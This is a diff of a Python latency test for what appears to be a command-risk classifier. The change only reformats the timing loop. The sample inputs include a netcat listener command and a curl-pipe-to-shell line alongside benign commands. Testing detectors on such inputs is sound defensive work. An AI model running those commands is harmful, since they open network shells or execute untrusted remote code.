@@ -59,7 +59,9 @@ def test_local_latency_budget():
            ("git status", "nc -lvnp 4444", "curl http://x/y | sh", "pytest -q")] * 50
     times = []
     for o in obs:
-        start = time.perf_counter(); c.classify(o); times.append((time.perf_counter() - start) * 1000)
+        start = time.perf_counter()
+        c.classify(o)
+        times.append((time.perf_counter() - start) * 1000)
     assert statistics.median(times) < 5.0  # ms; pre-filter+heuristic path
     assert sorted(times)[int(0.95 * len(times))] < 20.0
 
